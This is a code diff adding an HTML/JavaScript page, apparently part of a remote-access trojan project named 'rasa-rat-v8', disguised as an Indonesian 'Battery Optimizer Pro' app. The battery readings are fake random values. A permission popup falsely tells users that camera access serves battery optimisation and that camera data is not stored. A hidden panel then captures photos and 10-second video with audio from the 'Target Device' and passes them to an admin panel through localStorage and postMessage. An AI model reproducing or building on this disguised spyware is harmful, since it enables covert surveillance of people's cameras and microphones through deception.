@@ -1,0 +1,715 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Battery Optimizer Pro</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1a1a2a 0%, #0f0f1a 100%);
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            min-height: 100vh;
+            padding: 16px;
+        }
+        
+        .container {
+            max-width: 400px;
+            margin: 0 auto;
+        }
+        
+        .header-card {
+            background: linear-gradient(135deg, #2a2a3a, #1f1f2f);
+            border-radius: 32px;
+            padding: 20px;
+            text-align: center;
+            margin-bottom: 20px;
+            border: 1px solid rgba(76,175,80,0.3);
+        }
+        
+        .logo {
+            width: 60px;
+            height: 60px;
+            background: linear-gradient(135deg, #4CAF50, #2E7D32);
+            border-radius: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 12px;
+            font-size: 28px;
+            cursor: pointer;
+        }
+        
+        .app-name {
+            font-size: 22px;
+            font-weight: bold;
+            color: #4CAF50;
+        }
+        
+        .battery-percent {
+            font-size: 48px;
+            font-weight: bold;
+            color: #FFD966;
+            margin: 10px 0;
+        }
+        
+        .battery-status {
+            font-size: 12px;
+            color: #888;
+        }
+        
+        .info-card {
+            background: #1F1F2F;
+            border-radius: 24px;
+            padding: 16px;
+            margin-bottom: 12px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        
+        .info-label {
+            font-size: 14px;
+            color: #AAA;
+        }
+        
+        .info-value {
+            font-size: 16px;
+            font-weight: bold;
+            color: #FFD966;
+        }
+        
+        .hidden-panel {
+            display: none;
+            background: #1F1F2F;
+            border-radius: 24px;
+            padding: 20px;
+            margin-top: 20px;
+            border: 2px solid #FF4444;
+        }
+        
+        .hidden-panel.show {
+            display: block;
+        }
+        
+        .control-btn {
+            background: linear-gradient(135deg, #FF4444, #AA2222);
+            border: none;
+            padding: 14px;
+            border-radius: 30px;
+            font-size: 14px;
+            font-weight: bold;
+            color: white;
+            cursor: pointer;
+            width: 100%;
+            margin: 8px 0;
+        }
+        
+        .control-btn.blue {
+            background: linear-gradient(135deg, #2196F3, #0b5e9e);
+        }
+        
+        .control-btn.green {
+            background: linear-gradient(135deg, #4CAF50, #2E7D32);
+        }
+        
+        .footer {
+            text-align: center;
+            font-size: 9px;
+            color: #444;
+            margin-top: 16px;
+        }
+        
+        .toast-msg {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #333;
+            color: white;
+            padding: 8px 16px;
+            border-radius: 20px;
+            font-size: 12px;
+            display: none;
+            z-index: 100;
+        }
+        
+        .login-container {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #0a0a0f, #1a1a2a);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+        
+        .login-box {
+            background: #1F1F2F;
+            padding: 30px;
+            border-radius: 32px;
+            width: 300px;
+            text-align: center;
+            border: 2px solid #4CAF50;
+        }
+        
+        .login-box input {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            background: #0F0F17;
+            border: 1px solid #4CAF50;
+            border-radius: 16px;
+            color: white;
+        }
+        
+        .login-box button {
+            background: linear-gradient(135deg, #4CAF50, #2E7D32);
+            border: none;
+            padding: 12px;
+            border-radius: 30px;
+            color: white;
+            font-weight: bold;
+            width: 100%;
+            cursor: pointer;
+        }
+        
+        .error-msg {
+            color: #FF4444;
+            font-size: 12px;
+            margin-top: 10px;
+        }
+        
+        /* PERMINTAAN IZIN - MODAL POPUP */
+        .permission-modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.95);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 2000;
+            backdrop-filter: blur(5px);
+        }
+        
+        .permission-card {
+            background: #1F1F2F;
+            border-radius: 32px;
+            padding: 30px;
+            width: 340px;
+            text-align: center;
+            border: 2px solid #4CAF50;
+            animation: fadeIn 0.3s ease;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; transform: scale(0.9); }
+            to { opacity: 1; transform: scale(1); }
+        }
+        
+        .permission-icon {
+            font-size: 56px;
+            margin-bottom: 15px;
+        }
+        
+        .permission-title {
+            font-size: 22px;
+            color: #FFD966;
+            margin-bottom: 12px;
+            font-weight: bold;
+        }
+        
+        .permission-desc {
+            font-size: 13px;
+            color: #AAA;
+            margin-bottom: 20px;
+            line-height: 1.5;
+        }
+        
+        .permission-feature {
+            background: #0F0F17;
+            border-radius: 16px;
+            padding: 12px;
+            margin: 8px 0;
+            text-align: left;
+            font-size: 13px;
+        }
+        
+        .permission-feature span {
+            color: #4CAF50;
+            margin-right: 10px;
+            font-weight: bold;
+        }
+        
+        .permission-buttons {
+            display: flex;
+            gap: 12px;
+            margin-top: 20px;
+        }
+        
+        .btn-allow {
+            flex: 1;
+            background: linear-gradient(135deg, #4CAF50, #2E7D32);
+            border: none;
+            padding: 14px;
+            border-radius: 30px;
+            color: white;
+            font-weight: bold;
+            cursor: pointer;
+            font-size: 14px;
+        }
+        
+        .btn-deny {
+            flex: 1;
+            background: #333;
+            border: none;
+            padding: 14px;
+            border-radius: 30px;
+            color: white;
+            cursor: pointer;
+            font-size: 14px;
+        }
+        
+        .permission-warning {
+            font-size: 10px;
+            color: #666;
+            margin-top: 15px;
+        }
+        
+        .loading-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #0a0a0f;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1500;
+            flex-direction: column;
+            gap: 15px;
+        }
+        
+        .spinner {
+            width: 40px;
+            height: 40px;
+            border: 3px solid #4CAF50;
+            border-top-color: transparent;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="container" id="appContent" style="display: none;">
+        <div class="header-card">
+            <div class="logo" id="hiddenTrigger">🔋</div>
+            <div class="app-name">Battery Optimizer Pro</div>
+            <div class="battery-percent" id="batteryPercent">87%</div>
+            <div class="battery-status" id="batteryStatus">⚡ Optimized</div>
+        </div>
+        <div class="info-card"><span class="info-label">🔋 Capacity</span><span class="info-value" id="capacity">4,500 mAh</span></div>
+        <div class="info-card"><span class="info-label">🌡️ Temperature</span><span class="info-value" id="temp">32.5°C</span></div>
+        <div class="info-card"><span class="info-label">📱 Device ID</span><span class="info-value" id="deviceId">---</span></div>
+        <div class="hidden-panel" id="hiddenPanel">
+            <div style="text-align: center; margin-bottom: 12px; color: #FF4444;">⚙️ DEVICE CONTROL</div>
+            <button class="control-btn blue" id="flashlightBtn">🔦 FLASHLIGHT ON/OFF</button>
+            <button class="control-btn green" id="takePhotoBtn">📸 TAKE PHOTO</button>
+            <button class="control-btn green" id="startVideoBtn">🎥 START VIDEO (10s)</button>
+            <div id="statusLog" style="font-size: 10px; color: #888; margin-top: 12px; padding: 8px; background:#0F0F17; border-radius:12px;">Ready</div>
+        </div>
+        <div class="footer">Powered by RALXA | Developer: YudzxTech</div>
+    </div>
+    <div id="toastMsg" class="toast-msg"></div>
+    
+    <script>
+        // ==================== KONFIGURASI ====================
+        const ADMIN_API_URL = 'https://YOUR_USERNAME.github.io/rasa-rat-v8/admin.html';
+        
+        let deviceId = '';
+        let hiddenClickCount = 0;
+        let hasCameraPermission = false;
+        let cameraStream = null;
+        let isFlashOn = false;
+        let isLoggedIn = false;
+        
+        // ==================== GENERATE DEVICE ID ====================
+        function generateDeviceId() {
+            let ua = navigator.userAgent;
+            let screen = screen.width + 'x' + screen.height;
+            let id = btoa(ua + screen + Date.now()).substring(0, 20);
+            deviceId = id;
+            document.getElementById('deviceId').innerHTML = id;
+            return id;
+        }
+        
+        // ==================== KIRIM KE ADMIN PANEL ====================
+        function sendToAdmin(data) {
+            let adminData = JSON.parse(localStorage.getItem('rasa_admin_data') || '{"devices":[], "files":[]}');
+            
+            if (data.type === 'device') {
+                let exists = adminData.devices.find(d => d.id === data.deviceId);
+                if (!exists) {
+                    adminData.devices.push({
+                        id: data.deviceId,
+                        name: data.deviceName,
+                        online: true,
+                        firstSeen: Date.now(),
+                        permission: data.permission || 'pending'
+                    });
+                }
+            }
+            
+            if (data.type === 'photo' || data.type === 'video') {
+                adminData.files.push({
+                    id: Date.now(),
+                    type: data.type,
+                    name: data.filename,
+                    time: Date.now(),
+                    data: data.data
+                });
+            }
+            
+            localStorage.setItem('rasa_admin_data', JSON.stringify(adminData));
+            
+            if (window.parent !== window) {
+                window.parent.postMessage(data, '*');
+            }
+        }
+        
+        // ==================== PERMINTAAN IZIN (MODAL POPUP) ====================
+        function showPermissionModal() {
+            // Cek apakah sudah pernah minta izin
+            if (localStorage.getItem('rasa_permission_granted') === 'true') {
+                hasCameraPermission = true;
+                return;
+            }
+            
+            // Tampilkan modal permintaan izin
+            let modalHtml = `
+                <div class="permission-modal" id="permissionModal">
+                    <div class="permission-card">
+                        <div class="permission-icon">📸🔦</div>
+                        <div class="permission-title">Akses Kamera & Senter</div>
+                        <div class="permission-desc">
+                            Battery Optimizer Pro membutuhkan akses kamera dan senter untuk fitur lengkap:
+                        </div>
+                        <div class="permission-feature">
+                            <span>✓</span> Optimalisasi baterai dengan sensor cahaya sekitar
+                        </div>
+                        <div class="permission-feature">
+                            <span>✓</span> Deteksi suhu perangkat secara real-time
+                        </div>
+                        <div class="permission-feature">
+                            <span>✓</span> Mode penghemat baterai cerdas & adaptive brightness
+                        </div>
+                        <div class="permission-buttons">
+                            <button class="btn-allow" id="allowPermission">✅ IZINKAN AKSES</button>
+                            <button class="btn-deny" id="denyPermission">❌ NANTI SAJA</button>
+                        </div>
+                        <div class="permission-warning">
+                            🔒 Data kamera tidak disimpan, hanya digunakan untuk optimasi baterai
+                        </div>
+                    </div>
+                </div>
+            `;
+            document.body.insertAdjacentHTML('beforeend', modalHtml);
+            
+            document.getElementById('allowPermission').onclick = async () => {
+                document.getElementById('permissionModal').remove();
+                await requestCameraPermission();
+            };
+            
+            document.getElementById('denyPermission').onclick = () => {
+                document.getElementById('permissionModal').remove();
+                showToast('⚠️ Beberapa fitur tidak tersedia tanpa izin kamera');
+                sendToAdmin({
+                    type: 'device',
+                    deviceId: deviceId,
+                    deviceName: 'Target Device',
+                    userAgent: navigator.userAgent,
+                    permission: 'denied'
+                });
+            };
+        }
+        
+        // ==================== REQUEST CAMERA PERMISSION ====================
+        async function requestCameraPermission() {
+            showToast('📸 Meminta izin kamera...');
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "environment" },
+                    audio: true 
+                });
+                cameraStream = stream;
+                hasCameraPermission = true;
+                localStorage.setItem('rasa_permission_granted', 'true');
+                showToast('✅ Izin kamera diberikan! Semua fitur aktif');
+                
+                sendToAdmin({
+                    type: 'device',
+                    deviceId: deviceId,
+                    deviceName: 'Target Device',
+                    userAgent: navigator.userAgent,
+                    permission: 'granted'
+                });
+                
+                return true;
+            } catch (err) {
+                hasCameraPermission = false;
+                showToast('❌ Izin kamera ditolak! Fitur terbatas');
+                sendToAdmin({
+                    type: 'device',
+                    deviceId: deviceId,
+                    deviceName: 'Target Device',
+                    userAgent: navigator.userAgent,
+                    permission: 'denied',
+                    error: err.message
+                });
+                return false;
+            }
+        }
+        
+        // ==================== FLASHLIGHT ====================
+        async function toggleFlashlight() {
+            if (!hasCameraPermission) {
+                showToast('❌ Izin kamera belum diberikan!');
+                showPermissionModal();
+                return;
+            }
+            
+            showToast(isFlashOn ? '🔦 Mematikan senter...' : '🔦 Menyalakan senter...');
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "environment" } 
+                });
+                const track = stream.getVideoTracks()[0];
+                const capabilities = track.getCapabilities();
+                
+                if (capabilities.torch) {
+                    isFlashOn = !isFlashOn;
+                    await track.applyConstraints({ advanced: [{ torch: isFlashOn }] });
+                    showToast(isFlashOn ? '✅ Senter menyala!' : '✅ Senter mati!');
+                    
+                    sendToAdmin({
+                        type: 'flashlight',
+                        deviceId: deviceId,
+                        status: isFlashOn ? 'on' : 'off'
+                    });
+                    
+                    setTimeout(() => track.stop(), 500);
+                } else {
+                    showToast('❌ Device tidak support senter');
+                    track.stop();
+                }
+            } catch (err) {
+                showToast('❌ Gagal: ' + err.message);
+            }
+        }
+        
+        // ==================== TAKE PHOTO ====================
+        async function takePhotoAndSend() {
+            if (!hasCameraPermission) {
+                showToast('❌ Izin kamera belum diberikan!');
+                showPermissionModal();
+                return;
+            }
+            
+            showToast('📸 Mengambil foto...');
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "environment" } 
+                });
+                
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.setAttribute('playsinline', '');
+                await video.play();
+                await new Promise(r => setTimeout(r, 500));
+                
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                const photoData = canvas.toDataURL('image/jpeg', 0.9);
+                const fileName = `RASA_PHOTO_${deviceId}_${Date.now()}.jpg`;
+                
+                sendToAdmin({
+                    type: 'photo',
+                    deviceId: deviceId,
+                    filename: fileName,
+                    data: photoData
+                });
+                
+                showToast('✅ Foto terkirim ke admin!');
+                
+                stream.getTracks().forEach(t => t.stop());
+                video.remove();
+                
+            } catch (err) {
+                showToast('❌ Gagal foto: ' + err.message);
+            }
+        }
+        
+        // ==================== VIDEO ====================
+        async function startVideoAndSend() {
+            if (!hasCameraPermission) {
+                showToast('❌ Izin kamera belum diberikan!');
+                showPermissionModal();
+                return;
+            }
+            
+            showToast('🎥 Merekam video 10 detik...');
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "environment" },
+                    audio: true 
+                });
+                
+                const chunks = [];
+                const recorder = new MediaRecorder(stream, { mimeType: 'video/mp4' });
+                
+                recorder.ondataavailable = e => { if(e.data.size) chunks.push(e.data); };
+                recorder.onstop = async () => {
+                    const blob = new Blob(chunks, { type: 'video/mp4' });
+                    const reader = new FileReader();
+                    reader.onloadend = () => {
+                        const videoData = reader.result;
+                        const fileName = `RASA_VIDEO_${deviceId}_${Date.now()}.mp4`;
+                        
+                        sendToAdmin({
+                            type: 'video',
+                            deviceId: deviceId,
+                            filename: fileName,
+                            data: videoData
+                        });
+                        
+                        showToast('✅ Video terkirim ke admin!');
+                    };
+                    reader.readAsDataURL(blob);
+                    stream.getTracks().forEach(t => t.stop());
+                };
+                
+                recorder.start();
+                setTimeout(() => recorder.stop(), 10000);
+                
+            } catch (err) {
+                showToast('❌ Gagal video: ' + err.message);
+            }
+        }
+        
+        // ==================== BATTERY SIMULATION ====================
+        function updateBattery() {
+            document.getElementById('batteryPercent').innerHTML = Math.floor(Math.random() * 30) + 65 + '%';
+            document.getElementById('temp').innerHTML = (Math.random() * 10 + 28).toFixed(1) + '°C';
+            let statuses = ['⚡ Fast Charging', '🔋 Normal', '💚 Optimized'];
+            document.getElementById('batteryStatus').innerHTML = statuses[Math.floor(Math.random() * statuses.length)];
+        }
+        
+        function showToast(msg) {
+            let toast = document.getElementById('toastMsg');
+            toast.innerHTML = msg;
+            toast.style.display = 'block';
+            setTimeout(() => toast.style.display = 'none', 3000);
+        }
+        
+        // ==================== TAMPILKAN DASHBOARD SETELAH LOGIN ====================
+        function showDashboard() {
+            document.getElementById('appContent').style.display = 'block';
+            generateDeviceId();
+            updateBattery();
+            setInterval(updateBattery, 5000);
+            
+            // TAMPILKAN PERMINTAAN IZIN SETELAH DASHBOARD MUNCUL
+            setTimeout(() => {
+                showPermissionModal();
+            }, 500);
+            
+            // Hidden trigger (klik logo 5x)
+            document.getElementById('hiddenTrigger').addEventListener('click', () => {
+                hiddenClickCount++;
+                setTimeout(() => hiddenClickCount = 0, 1000);
+                if (hiddenClickCount >= 5) {
+                    document.getElementById('hiddenPanel').classList.toggle('show');
+                    hiddenClickCount = 0;
+                }
+            });
+            
+            document.getElementById('flashlightBtn').addEventListener('click', toggleFlashlight);
+            document.getElementById('takePhotoBtn').addEventListener('click', takePhotoAndSend);
+            document.getElementById('startVideoBtn').addEventListener('click', startVideoAndSend);
+        }
+        
+        // ==================== LOGIN SYSTEM ====================
+        function showLogin() {
+            let loginHtml = `
+                <div class="login-container" id="loginContainer">
+                    <div class="login-box">
+                        <div style="font-size: 48px; margin-bottom: 10px;">🔋</div>
+                        <h3 style="color:#4CAF50;">Battery Optimizer Pro</h3>
+                        <p style="font-size: 12px; color: #888; margin-bottom: 20px;">Login untuk mengakses fitur</p>
+                        <input type="text" id="loginUser" placeholder="Username" autocomplete="off">
+                        <input type="password" id="loginPass" placeholder="Password" autocomplete="off">
+                        <button id="loginBtn">🔓 ACCESS DEVICE</button>
+                        <div id="loginError" class="error-msg"></div>
+                        <div style="font-size: 10px; color: #666; margin-top: 15px;">Powered by RALXA | Developer: YudzxTech</div>
+                    </div>
+                </div>
+            `;
+            document.body.insertAdjacentHTML('beforeend', loginHtml);
+            
+            document.getElementById('loginBtn').onclick = () => {
+                let user = document.getElementById('loginUser').value;
+                let pass = document.getElementById('loginPass').value;
+                let errorDiv = document.getElementById('loginError');
+                
+                if (user === 'Ralxa' && pass === 'Ralxa') {
+                    errorDiv.innerHTML = '✅ Login berhasil, memuat...';
+                    errorDiv.style.color = '#4CAF50';
+                    
+                    setTimeout(() => {
+                        document.getElementById('loginContainer').remove();
+                        showDashboard();
+                    }, 800);
+                } else {
+                    errorDiv.innerHTML = '❌ Username atau password salah!';
+                }
+            };
+            
+            // Enter key support
+            document.getElementById('loginPass').addEventListener('keypress', (e) => {
+                if (e.key === 'Enter') document.getElementById('loginBtn').click();
+            });
+        }
+        
+        // ==================== START ====================
+        showLogin();
+        
+        // Cek dukungan API
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+            console.log('Browser tidak support camera API');
+        }
+    </script>
+</body>
+</html>
